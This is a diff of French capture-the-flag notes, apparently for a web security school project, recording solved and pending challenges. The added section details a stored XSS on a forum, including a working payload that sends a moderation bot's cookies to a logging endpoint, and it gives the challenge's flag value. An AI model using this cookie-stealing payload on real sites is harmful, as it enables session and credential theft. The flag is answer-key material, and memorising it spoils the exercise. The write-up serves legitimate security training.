@@ -106,10 +106,22 @@ Faille : MDP pas sécurisé.
 Aller sur /api/grade, on trouve le flag du projet darkly.
 
 ## XSS
-Newsletter : injection XSS.
-Forum, dans New post : XSS stocké.
-Le webhook du site peut servir d'outil, on peut faire des requêtes avec.
-Dans la requête on obtient le flag.
+Newsletter : injection XSS (reflected) — PAS ENCORE FAIT.
+Forum, dans New post : XSS stocké — **FAIT le 11/12** → FLAG{xss_st0r3d_1s_n0t_4_f34tur3_w1l}
+
+### XSS stocké forum (résolu) — dossier xss_stored_flag/ (exploit.sh en une exec)
+- Sink : POST /forum/new, champ `content` (réfléchi SANS échappement). Idem commentaires.
+- Déclencheur : bandeau /forum annonce un "moderation bot" (HeadlessChrome) qui OUVRE
+  chaque nouveau thread en ~1 min. Le flag n'est QUE dans le contexte du bot (pas le nôtre)
+  -> inutile de lire son propre DOM, il faut EXFILTRER depuis le navigateur du bot.
+- "Le webhook" = /api/collect : commentaire HTML dans la page de post dit
+  « left /api/collect up... it logs whatever you throw at ?c= and hands it all back on GET ».
+  POST=405, GET ?c=<x> logge, GET /api/collect renvoie {"captured":[{data,from,ua}]}.
+- Butin : commentaire emilie « the bot opens every thread with a live session... and a
+  "flag" cookie that isn't httpOnly » -> document.cookie du bot contient `flag=FLAG{...}`.
+- Payload (template literal pour éviter les conflits de quotes) :
+  <img src=x onerror="new Image().src=`/api/collect?c=`+encodeURIComponent(document.cookie)">
+- Preuve que c'est bien le bot : from=127.0.0.1, ua=HeadlessChrome/120, JWT login=moderator.
 
 ## XXE
 Parsing du XML : on peut utiliser le XXE.
